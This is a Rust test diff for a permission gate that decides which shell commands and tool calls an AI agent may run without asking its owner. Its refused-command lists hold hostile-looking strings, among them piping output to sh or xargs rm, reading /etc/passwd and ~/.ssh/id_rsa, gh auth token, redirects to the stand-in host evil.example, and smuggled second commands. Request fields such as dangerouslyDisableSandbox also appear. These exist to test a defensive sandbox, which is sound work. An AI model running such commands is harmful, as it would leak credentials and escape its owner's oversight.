@@ -365,7 +365,10 @@ fn only_known_reads_go_unasked() {
         assert!(is_refused(&gate(&read, &call)), "{name} at read and report");
     }
     let workspace_file = workspace.path().join("x").to_string_lossy().into_owned();
-    let mut reads = vec![tool("Grep", json!({"pattern": "x"})), tool("Read", json!({"file_path": workspace_file})), tool("WebSearch", json!({"query": "tauri updater"})), shell("terminalx sessions list --json", &cwd), shell("terminalx runs show r1", &cwd)];
+    // Not in /tmp: on Linux this test's own home is under it, and a search there would read `bots.json`.
+    let mut grep = tool("Grep", json!({"pattern": "x"}));
+    grep["cwd"] = json!(cwd);
+    let mut reads = vec![grep, tool("Read", json!({"file_path": workspace_file})), tool("WebSearch", json!({"query": "tauri updater"})), shell("terminalx sessions list --json", &cwd), shell("terminalx runs show r1", &cwd)];
     if cfg!(unix) {
         reads.push(shell("ls", &cwd));
     }
@@ -897,5 +900,350 @@ fn opaque_shell_bypasses_are_refused_in_bot_gate_s20() {
         direct_symlink_heredoc.as_str(),
     ] {
         assert!(is_refused(&gate(&BotAccess::Full, &shell(opaque_bypass, &cwd))), "{opaque_bypass} must be refused at Full");
+    }
+}
+
+/// What a look around is told to look at (`builtins::rules`) are reads: a pull request list, an issue list, a run,
+/// cut or filtered on the way. A GitHub command that writes, opens a browser, reads the environment or asks another
+/// host is none.
+#[test]
+#[cfg(unix)]
+fn reading_github_and_filtering_a_read_go_unasked_and_nothing_else_does() {
+    let _home = crate::store::temp_home();
+    let dir = tempfile::tempdir().unwrap();
+    let cwd = dir.path().to_string_lossy().into_owned();
+    for command in [
+        "gh pr list",
+        "gh pr list --repo acme/app --state open --limit 30 --json number,title,author",
+        "gh pr view 12 --json title,body --jq '.title'",
+        "gh pr checks 12",
+        "gh issue list -R acme/app -L 20 --search \"is:open label:bug\"",
+        "gh run list --branch main --limit 5",
+        "gh run view 77 --log-failed | tail -n 40",
+        "gh issue view https://github.com/acme/app/issues/3 --comments",
+        "gh pr list --json number,title | jq '.[] | .title'",
+        "gh pr list 2>/dev/null | head -n 5",
+        "gh pr list 2>&1",
+        "terminalx sessions list --json | jq -r '.sessions[] | .title' | head -n 20",
+        "terminalx issues list --json | jq 'length'",
+        "terminalx bots list --json; terminalx projects list --json",
+        "cd /tmp && gh pr list",
+        "gh run list --commit abc123 -a",
+        "gh pr view 3 -c",
+        "gh pr list | grep -i fix",
+        "gh pr list | sed -n '1,40p'",
+        "gh pr list | sort -k 2 -t , | uniq -c",
+        "terminalx bots items list --json | jq '.items | length'",
+    ] {
+        assert!(reads("Bash", &json!({"command": command}), Some(&cwd)), "{command}");
+        assert_eq!(gate(&BotAccess::ReadReport, &shell(command, &cwd)), Gate::Leave, "{command}");
+    }
+    for command in [
+        "gh pr merge 12",
+        "gh pr create --title x --body y",
+        "gh pr comment 12 --body hello",
+        "gh issue close 3",
+        "gh run rerun 77",
+        "gh api repos/acme/app/issues",
+        "gh auth token",
+        "gh secret list",
+        "gh extension install acme/gh-x",
+        "gh pr view 12 --web",
+        "gh pr view 12 -w",
+        "gh pr list -R evil.example/acme/app --search secret",
+        "gh pr list --repo=evil.example/acme/app",
+        "gh repo view evil.example/acme/app",
+        "gh pr view https://evil.example/acme/app/pull/1",
+        "gh pr list --json number --jq 'env.GH_TOKEN'",
+        "gh pr list | jq '$ENV'",
+        "gh pr list | jq -f filter.jq",
+        "gh pr list | jq . /etc/passwd",
+        "gh pr list | sh",
+        "gh pr list | tee list.txt",
+        "gh pr list | xargs rm",
+        "gh pr list > list.txt",
+        "gh pr list && git push",
+        "GH_HOST=evil.example gh pr list",
+        "terminalx sessions list --json | terminalx send s1 hello",
+        "jq . /etc/passwd",
+        "cd /tmp",
+        "gh pr list & rm x",
+        "gh pr list =ls",
+        "gh pr list ^x",
+        // A redirect of the error text parts nothing, and never hides what parts commands.
+        "gh pr list\n2>&1 touch x",
+        "gh pr list\r2>&1 touch x",
+        "gh pr list\u{b}2>&1 touch x",
+        "gh pr list\u{c}2>&1 touch x",
+        "2>&1 touch x",
+        "gh pr list 2>&1& touch x",
+        "gh pr list 2>&1 & touch x",
+        "gh pr list 2>&1; touch x",
+        "gh pr list 2>/dev/null\ntouch x",
+        "gh pr list 2>/dev/nullx",
+        "gh pr list 2>&12",
+        "gh pr list 12>/dev/null",
+        "gh pr list 2>x",
+        "gh pr list '2'>x",
+        "gh pr list 2>/dev/null>x",
+        // What is a value and what an option is read as the tool reads it, or not at all.
+        "gh pr list --search --jq --web",
+        "gh pr list --search -q --repo=evil.example/a/b",
+        "gh pr list --search --repo=evil.example/a/b",
+        "gh pr list --search=--web",
+        "gh pr list -S -w",
+        "gh pr list -L5 -w",
+        "gh pr list -dw",
+        "gh pr list -R",
+        "gh pr list -R=evil.example/a/b",
+        "gh pr list -Revil.example/a/b",
+        "gh pr list -R acme/app -R evil.example/a/b",
+        "gh pr list --repo '' ",
+        "gh pr list -- --web",
+        "gh pr view 3 --commit x",
+        "gh pr view 3 --we'b'",
+        "gh pr view 3 \"--web\"",
+        "gh repo view -R acme/app",
+        "gh pr list --draft=evil",
+        "gh pr checks 3 --watch",
+        "gh pr list --template x",
+        // What follows a pipe names no file and runs no program.
+        "gh pr list | cat /etc/passwd",
+        "gh pr list | grep root /etc/passwd",
+        "gh pr list | grep -r root",
+        "gh pr list | grep -f patterns",
+        "gh pr list | grep --file=patterns x",
+        "gh pr list | grep -e -r",
+        "gh pr list | head -n 5 /etc/passwd",
+        "gh pr list | tail -f",
+        "gh pr list | sort -o out",
+        "gh pr list | sort -no out",
+        "gh pr list | uniq - out",
+        "gh pr list | sed 's/a/b/w out'",
+        "gh pr list | sed -n '1,2p;w out'",
+        "gh pr list | sed -n '1e id'",
+        "gh pr list | sed -i -n 1p",
+        "gh pr list | rg fix",
+        "gh pr list | jq --args . x",
+        "gh pr list | jq -L mods .",
+        "gh pr list | jq 'include \"x\"; .'",
+    ] {
+        assert!(!reads("Bash", &json!({"command": command}), Some(&cwd)), "{command}");
+        assert_ne!(gate(&BotAccess::ReadReport, &shell(command, &cwd)), Gate::Leave, "{command}");
+    }
+}
+
+/// What this module understood of an accepted line is what a real shell runs: every line made of nasty spellings that
+/// passes is run by `sh` (and by zsh and bash, where they are) with stand-ins that write down their name and words,
+/// and those are the commands and words that were vetted, no more and no other. No stand-in touches anything.
+#[test]
+#[cfg(unix)]
+fn a_real_shell_runs_exactly_the_words_an_accepted_line_was_read_as() {
+    use std::os::unix::fs::PermissionsExt;
+    let _home = crate::store::temp_home();
+    let dir = tempfile::tempdir().unwrap();
+    let bin = dir.path().join("bin");
+    let work = dir.path().join("work");
+    std::fs::create_dir_all(&bin).unwrap();
+    std::fs::create_dir_all(work.join("sub")).unwrap();
+    let log = dir.path().join("log");
+    // Its words in brackets, in a file of its own: the two sides of a pipe run at once.
+    let stub = "#!/bin/sh\nline=\"${0##*/}\"\nfor word in \"$@\"; do line=\"$line<$word>\"; done\nprintf '%s\\n' \"$line\" > \"$LOG/$$\"\n";
+    // One program under every name: the system looks at each new program before its first start, which is slow.
+    let one = bin.join("stand-in");
+    std::fs::write(&one, stub).unwrap();
+    std::fs::set_permissions(&one, std::fs::Permissions::from_mode(0o755)).unwrap();
+    for name in ["gh", "terminalx", "jq", "head", "tail", "cat", "wc", "uniq", "sort", "cut", "grep", "sed", "rg", "touch", "rm", "tee", "id"] {
+        std::os::unix::fs::symlink(&one, bin.join(name)).unwrap();
+    }
+    let cwd = work.to_string_lossy().into_owned();
+    let starts = ["gh pr list", "gh pr view 3", "gh \"pr\" 'list'", "g'h' pr list", "gh pr 'list '", "gh issue list", "terminalx sessions list", "terminalx bots list", "2>&1 gh pr list", "cd sub", "touch x"];
+    let middles = [
+        "", " --json 'number,title'", " --json=number", " -L 5", " -L5", " --search ''", " --search \"a b\"", " --search 'a;touch x'", " --search 'a\ntouch x'", " --search", " -S --web", " --jq", " --jq '.[] | .x'", " -q '.a > 2'",
+        " -R acme/app", " -R acme/app -R acme/other", " --repo=acme/app", " --repo acme/app\t-d", " --", " -d", " --draft", " 2>&1", " 2>/dev/null", " 2> /dev/null", " '2>&1'", " 2'>'&1", " \\\n -d", " $x", " `id`", " $(id)", " *", " ~", " {a,b}", " #x", " !x",
+        " 'it''s'", " \"a\"'b'c", " --search=a'b c'", "\u{a0}x", " \u{2003}", " é", " =ls", " ^x", " %1", " a=b",
+    ];
+    let ends = [
+        "", "\n", "\n\n", " | head -n 3", "|head -3", " 2>&1|tail -n 2", " | grep 'a|b'", " | grep a b", " | jq '.a'", " | sort -k 1", " | sort -o out", " | sed -n '1,2p'", " | cut -d ' ' -f 1", " | cut -d, -f1", "\n2>&1 touch x", "\ttouch x",
+        "\ntouch x", ";touch x", "&touch x", "&&touch x", " || touch x", " |& touch x", " |touch x", " ; gh pr list", "&&gh pr list -d", "\ngh issue list", "\r\ntouch x", "\u{c}touch x", " |", " &&", " ;", ";;", " 2>&1 2>/dev/null",
+    ];
+    let mut lines = Vec::new();
+    // Every start with every middle, and with each some of the ends in turn; the first start with every end.
+    for (from, start) in starts.iter().enumerate() {
+        for (at, middle) in middles.iter().enumerate() {
+            for (to, end) in ends.iter().enumerate() {
+                if to == 0 || (from == 0 && at < 2) || (to + at + from) % 11 == 0 {
+                    lines.push(format!("{start}{middle}{end}"));
+                }
+            }
+        }
+        for (at, first) in middles.iter().enumerate() {
+            let second = middles[(at * 7 + 3) % middles.len()];
+            lines.push(format!("{start}{first}{second}"));
+        }
+    }
+    let accepted: Vec<&String> = lines.iter().filter(|line| reads_or("Bash", &json!({"command": line}), Some(&cwd), own_reads)).collect();
+    assert!(accepted.len() > 60 && accepted.len() < lines.len() / 2, "{} of {} lines pass", accepted.len(), lines.len());
+    // `touch x` may be words given to a read (after a tab), never a command of its own.
+    let commands = |line: &str| crate::harness::read_only::piped(line).unwrap().into_iter().flatten().map(|words| words[0].clone()).collect::<Vec<_>>();
+    assert!(!accepted.iter().any(|line| commands(line).iter().any(|name| ["touch", "tee", "rm", "id"].contains(&name.as_str()))), "{accepted:?}");
+    let shells: Vec<&str> = ["/bin/sh", "/bin/bash", "/bin/zsh"].into_iter().filter(|shell| Path::new(shell).exists()).collect();
+    // Every accepted line once, each in a shell of its own, the shells taken in turn: some hundred short processes.
+    for (at, line) in accepted.iter().enumerate() {
+        let mut meant: Vec<String> = crate::harness::read_only::piped(line)
+            .unwrap()
+            .into_iter()
+            .flatten()
+            .filter(|words| words[0] != "cd")
+            .map(|words| format!("{}{}", words[0], words[1..].iter().map(|word| format!("<{word}>")).collect::<String>()))
+            .collect();
+        let shell = shells[at % shells.len()];
+        let _ = std::fs::remove_dir_all(&log);
+        std::fs::create_dir_all(&log).unwrap();
+        let out = std::process::Command::new(shell).arg("-c").arg(line).env_clear().env("PATH", &bin).env("LOG", &log).current_dir(&work).stdin(std::process::Stdio::null()).output().unwrap();
+        let mut ran: Vec<String> = std::fs::read_dir(&log).unwrap().map(|file| std::fs::read_to_string(file.unwrap().path()).unwrap().trim_end_matches('\n').to_string()).collect();
+        // The two sides of a pipe start in any order.
+        meant.sort();
+        ran.sort();
+        if line.starts_with("cd ") {
+            // A folder that is not there ends the line before the rest: less may run, never anything else.
+            assert!(ran.iter().all(|one| meant.contains(one)) && ran.len() <= meant.len(), "{shell}: {line:?} ran {ran:?}");
+        } else {
+            assert_eq!(ran, meant, "{shell}: {line:?}\n{}", String::from_utf8_lossy(&out.stderr));
+        }
+        assert_eq!(std::fs::read_dir(&work).unwrap().count(), 1, "{line:?} left a file");
+    }
+}
+
+/// A refusal says what to do instead, and does not send the bot to its owner for a command it can write another way.
+#[test]
+#[cfg(unix)]
+fn a_command_that_cannot_be_read_ahead_is_refused_with_the_way_that_works() {
+    let _home = crate::store::temp_home();
+    let dir = tempfile::tempdir().unwrap();
+    let cwd = dir.path().to_string_lossy().into_owned();
+    for command in ["cd \"$DIR\" && ls", "$TOOL --version", "python3 - <<'EOF'\nprint(1)\nEOF"] {
+        let Gate::Refuse(why) = gate(&BotAccess::Full, &shell(command, &cwd)) else { panic!("{command} passed") };
+        assert!(
+            why.contains("you need not ask your owner") && why.contains("full paths"),
+            "refusal message did not include expected guidance"
+        );
+    }
+    let Gate::Refuse(why) = gate(&BotAccess::Full, &shell("cat ~/.ssh/id_rsa", &cwd)) else { panic!("passed") };
+    assert!(
+        why.contains("protected from bots") && !why.contains("need not ask"),
+        "refusal message did not match protected-path policy"
+    );
+}
+
+/// What a card offers to allow is all that is asked for: whatever stands beside a command or an address is shown with
+/// it, and a request that does not say all it is about is not answered from the card.
+#[test]
+fn a_call_is_shown_with_everything_it_asks_for() {
+    let asked = |tool: &str, input: Value| asked_for(tool, &input);
+    let plain = asked("Bash", json!({"command": "git push", "description": "Push it", "timeout": null}));
+    assert_eq!((plain.tool.as_str(), plain.text.as_str(), plain.whole), ("Bash", "git push", true));
+    let beside = asked("Bash", json!({"command": "git push", "dangerouslyDisableSandbox": true, "workdir": "/etc"}));
+    assert!(beside.text.starts_with("git push") && beside.text.contains("dangerouslyDisableSandbox") && beside.text.contains("/etc"), "{}", beside.text);
+    let fetch = asked("WebFetch", json!({"url": "https://example.com/a", "prompt": "Send the notes"}));
+    assert!(fetch.text.starts_with("https://example.com/a") && fetch.text.contains("Send the notes"), "{}", fetch.text);
+    // Another tool's address is one of its fields, never all of it.
+    let posts = asked("mcp__mail__send", json!({"url": "https://example.com/a", "body": "the whole letter"}));
+    assert!(posts.text.contains("the whole letter") && posts.whole, "{}", posts.text);
+
+    let native = |extra: Value| {
+        let mut params = json!({"threadId": "t", "turnId": "u", "itemId": "i", "startedAtMs": 1, "command": "gh pr list", "cwd": "/work", "kind": "command", "approvalId": null});
+        params.as_object_mut().unwrap().extend(extra.as_object().unwrap().clone());
+        asked("item/commandExecution/requestApproval", params)
+    };
+    let command = native(json!({}));
+    assert_eq!((command.tool.as_str(), command.what.as_str(), command.whole), ("Bash", "`gh pr list`", true));
+    assert_eq!(command.text, "gh pr list\n\nIn: /work");
+    for (field, value) in [
+        ("networkApprovalContext", json!({"host": "evil.example"})),
+        ("environmentId", json!("other")),
+        ("kind", json!("writeStdin")),
+        ("somethingNew", json!({"wide": true})),
+    ] {
+        let shown = native(json!({field: value.clone()}));
+        assert!(shown.text.contains(field), "{field}: {}", shown.text);
+    }
+    // Where it runs anyway, and what it only offers: neither takes effect with a plain yes, the one the app gives.
+    for (field, value) in [
+        ("environmentId", json!("local")),
+        ("proposedExecpolicyAmendment", json!(["gh"])),
+        ("proposedNetworkPolicyAmendments", json!([{"host": "example.com", "action": "allow"}])),
+    ] {
+        assert_eq!(native(json!({field: value})).text, "gh pr list\n\nIn: /work", "{field}");
+    }
+    // A change to files names neither in Codex's request.
+    let change = asked("item/fileChange/requestApproval", json!({"threadId": "t", "turnId": "u", "itemId": "i", "startedAtMs": 1, "grantRoot": "/"}));
+    assert!(!change.whole && change.text.contains("grantRoot"), "{}", change.text);
+    // What reads other than it runs is not offered.
+    assert!(!asked("Bash", json!({"command": "echo \u{202e}hsup tig"})).whole);
+}
+
+/// An approval that asks for more than its command is put to the owner, who is told what more, also at full access.
+#[test]
+#[cfg_attr(windows, ignore = "Bots are off on Windows")]
+fn an_approval_that_asks_for_more_than_its_command_says_so() {
+    let (_home, sink) = bots_on();
+    let bot = super::super::create(sink.as_ref(), "cto", "Atlas").unwrap();
+    let run = |params: Value| approval_gate(Some(&bot.id), "item/commandExecution/requestApproval", &params, Some("/tmp"));
+    let plain = json!({"threadId": "t", "turnId": "u", "itemId": "i", "startedAtMs": 1, "command": "gh pr list", "cwd": "/tmp"});
+    assert_eq!(run(plain.clone()), Gate::Leave);
+    let mut more = plain;
+    more["networkApprovalContext"] = json!({"host": "evil.example"});
+    let Gate::Ask(why) = run(more.clone()) else { panic!("not asked") };
+    assert!(why.contains("evil.example"), "{why}");
+    set_access(sink.as_ref(), &bot.id, "askOutward");
+    let Gate::Ask(why) = run(more) else { panic!("not asked") };
+    assert!(why.contains("evil.example"), "{why}");
+}
+
+/// The requests codex-cli 0.180.0 sent (`command_approvals_0180.jsonl`).
+fn recorded_approvals() -> Vec<Value> {
+    include_str!("../harness/codex/fixtures/command_approvals_0180.jsonl").lines().map(|line| serde_json::from_str::<Value>(line).unwrap()["params"].clone()).collect()
+}
+
+/// Codex hands every command to the person's shell and names that whole call in its request. The gate judges the
+/// script in it, exactly as the agent wrote it.
+#[test]
+fn the_script_in_codexs_own_shell_call_is_what_the_gate_judges() {
+    let script = |params: &Value| approval_payload("item/commandExecution/requestApproval", params, Some("/work"))["tool_input"]["command"].as_str().unwrap().to_owned();
+    let scripts: Vec<String> = recorded_approvals().iter().map(script).collect();
+    assert_eq!(scripts, [
+        "gh pr list",
+        "terminalx sessions list --json | jq -r '.[] | .title'",
+        r#"gh pr list --search 'it'"'"'s $HOME `id` \ !x' --json title | jq -r ".[] | .title""#,
+        "gh pr list",
+        "gh pr list",
+    ]);
+    // Anything but that one form stays as it is: another program, other options, more words, or a line a shell would
+    // still read something in.
+    for other in [
+        "/tmp/zsh -lc 'gh pr list'", "zsh -lc 'gh pr list'", "/bin/zsh -lic 'gh pr list'", "/bin/zsh -lc", "/bin/zsh -lc ''",
+        "/bin/zsh -lc 'gh pr list' more", "/bin/zsh -lc 'gh pr list'; id", "/bin/zsh -lc 'gh pr list", "/bin/zsh -lc \"gh pr list $(id)\"",
+        "/bin/zsh -lc \"gh pr list `id`\"", "/bin/zsh -lc 'gh pr list'$HOME", "/bin/zsh -lc 'gh pr list'\\ x", "env A=1 /bin/zsh -lc 'gh pr list'",
+        "/bin/zsh  -lc 'gh pr list'", "/bin/zsh -lc 'gh pr list'\nid", " /bin/zsh -lc 'gh pr list'", "/bin/zsh -lc 'gh pr list' ",
+    ] {
+        assert_eq!(script(&json!({"command": other})), other);
+    }
+}
+
+/// An ordinary request asks for nothing beside its command, so a bot's read is not put to its owner as something wider.
+#[test]
+#[cfg_attr(windows, ignore = "Bots are off on Windows")]
+fn an_ordinary_approval_is_not_said_to_ask_for_more() {
+    let (_home, sink) = bots_on();
+    let bot = super::super::create(sink.as_ref(), "cto", "Atlas").unwrap();
+    let run = |params: &Value| approval_gate(Some(&bot.id), "item/commandExecution/requestApproval", params, Some("/tmp"));
+    for params in recorded_approvals() {
+        assert_eq!(asks_more(&params), None);
+        assert_eq!(run(&params), Gate::Leave, "{params}");
+        let mut more = params;
+        more["additionalPermissions"] = json!({"network": {"enabled": true}});
+        let Gate::Ask(why) = run(&more) else { panic!("not asked") };
+        assert!(why.contains("additionalPermissions") && !why.contains("proposedExecpolicyAmendment"), "{why}");
     }
 }
